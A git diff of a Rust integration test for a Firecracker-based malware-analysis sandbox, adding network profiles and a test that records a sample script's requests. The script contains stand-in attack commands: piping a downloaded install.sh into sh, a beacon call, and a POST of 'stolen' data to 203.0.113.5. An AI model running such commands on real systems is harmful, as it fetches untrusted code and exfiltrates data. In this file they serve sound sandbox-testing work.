@@ -4,6 +4,8 @@
 //! also have the dynamic image.
 
 mod common;
+#[path = "common/origin.rs"]
+mod origin;
 
 use std::fs;
 use std::os::unix::fs::{MetadataExt as _, PermissionsExt as _};
@@ -14,6 +16,7 @@ use std::time::{Duration, Instant};
 use common::TestServer;
 use uuid::Uuid;
 use zorva_analyzer::images::{ImageName, verify_image};
+use zorva_analyzer::network::{NetworkResult, RunNetwork};
 use zorva_analyzer::sandbox::{
     BackendOptions, FirecrackerBackend, FirecrackerBinaries, HostPaths, RunSpec,
     SandboxBackend as _, detect_backend,
@@ -32,12 +35,13 @@ while [ $# -gt 0 ]; do
     --id) id=$2 ;;
     --exec-file) exec=$2 ;;
     --chroot-base-dir) base=$2 ;;
+    --netns) enter="nsenter --net=$2" ;;
     --) shift; break ;;
   esac
   shift
 done
 cd "$base/${exec##*/}/$id/root" || exit 1
-exec "$exec" --id "$id" "$@"
+exec $enter "$exec" --id "$id" "$@"
 "#;
 
 fn env(name: &str) -> PathBuf {
@@ -64,7 +68,8 @@ impl Host {
             slots: 1,
         };
         let mut jailer = binaries.jailer.clone();
-        if uid != 0 {
+        // A user namespace has a root user that cannot make device files.
+        if uid != 0 || std::env::var_os("ZORVA_TEST_FAKE_JAILER").is_some() {
             jailer = dir.join("jailer");
             fs::write(&jailer, FAKE_JAILER).unwrap();
             fs::set_permissions(&jailer, fs::Permissions::from_mode(0o755)).unwrap();
@@ -91,6 +96,36 @@ impl Host {
     }
 
     async fn try_run(&self, kind: SampleKind, sample: &[u8], seconds: u64) -> DynamicRunResult {
+        self.run_with(kind, sample, seconds, None).await
+    }
+
+    /// Runs a script with a network.
+    async fn run_online(
+        &self,
+        profile: NetworkProfile,
+        script: &str,
+    ) -> (DynamicRunResult, NetworkResult) {
+        let program = Path::new(env!("CARGO_BIN_EXE_zorva-analyzer"));
+        let dir = self.dir.join(format!("network-{}", Uuid::new_v4()));
+        let network = RunNetwork::start(program, profile, &dir, 4321)
+            .await
+            .unwrap();
+        let result = self
+            .run_with(SampleKind::Script, script.as_bytes(), 60, Some(&network))
+            .await;
+        let network = network.finish().await.unwrap();
+        println!("{:#?}", network.record);
+        assert_eq!(result.tool_errors, []);
+        (result, network)
+    }
+
+    async fn run_with(
+        &self,
+        kind: SampleKind,
+        sample: &[u8],
+        seconds: u64,
+        network: Option<&RunNetwork>,
+    ) -> DynamicRunResult {
         let disk = self.dir.join(format!("sample-{}", Uuid::new_v4()));
         fs::write(&disk, sample).unwrap();
         let size = sample.len() as u64;
@@ -104,7 +139,7 @@ impl Host {
             vcpus: 2,
             memory_mib: 1024,
             cpu_set: None,
-            network_profile: NetworkProfile::None,
+            network: network.map(|network| network.attachment.clone()),
             vsock_port: AGENT_PORT,
         };
         let started = Instant::now();
@@ -117,7 +152,7 @@ impl Host {
             kind,
             interpreter: None,
             time_limit_secs: seconds,
-            network: None,
+            network: network.map(|network| network.guest.clone()),
         };
         let session = async {
             let stream = handle.connect().await.map_err(|error| error.to_string())?;
@@ -252,4 +287,72 @@ async fn dynamic_runs_start_programs() {
         "{:?}",
         result.exit
     );
+}
+
+#[tokio::test]
+#[ignore = "needs root or a user namespace, /dev/kvm and a built dynamic image"]
+async fn dynamic_runs_have_the_network_of_their_profile() {
+    let server = TestServer::start().await;
+    let host = Host::new(&server).await;
+    let script = "#!/bin/bash
+curl -fsS https://download.example.com/install.sh | sh || exit 10
+curl -fsS http://198.51.100.9/beacon || exit 11
+curl -fsS -d stolen https://203.0.113.5/upload || exit 12
+python3 -c 'import urllib.request as r; r.urlopen(\"https://python.example.org/\").read()' || exit 13
+";
+    let (result, network) = host.run_online(NetworkProfile::Simulated, script).await;
+    assert_eq!(result.exit, SampleExit::Code(0));
+    let requests: Vec<String> = network
+        .record
+        .requests
+        .iter()
+        .map(|r| format!("{} {}", r.method, r.url))
+        .collect();
+    assert_eq!(
+        requests,
+        [
+            "GET https://download.example.com/install.sh",
+            "GET http://198.51.100.9/beacon",
+            "POST https://203.0.113.5/upload",
+            "GET https://python.example.org/",
+        ]
+    );
+    assert_eq!(
+        network.record.dns_names,
+        ["download.example.com", "python.example.org"]
+    );
+    assert!(fs::metadata(&network.capture).unwrap().len() > 5000);
+
+    let _origin = origin::Origin::start(server.state_dir()).await;
+    let script = format!(
+        "#!/bin/bash
+curl -fsS -o /tmp/tool http://{0}/tool || exit 10
+sudo curl -fsS http://{0}/tool || exit 11
+curl -fsS --noproxy '*' -m 5 http://{0}/tool && exit 12
+curl -fsS http://{1}/ && exit 13
+getent hosts secret.example.com && exit 14
+exit 0
+",
+        origin::ORIGIN,
+        origin::HOST
+    );
+    let (result, network) = host.run_online(NetworkProfile::Proxied, &script).await;
+    assert_eq!(result.exit, SampleExit::Code(0));
+    let requests: Vec<_> = network
+        .record
+        .requests
+        .iter()
+        .map(|r| (r.status, r.sha256.clone()))
+        .collect();
+    let tool = result.files.iter().find(|file| file.path == "/tmp/tool");
+    let hash = Some(tool.unwrap().sha256.clone());
+    assert_eq!(
+        requests,
+        [
+            (Some(200), hash.clone()),
+            (Some(200), hash),
+            (Some(403), None)
+        ]
+    );
+    assert_eq!(network.record.dns_names, ["secret.example.com"]);
 }
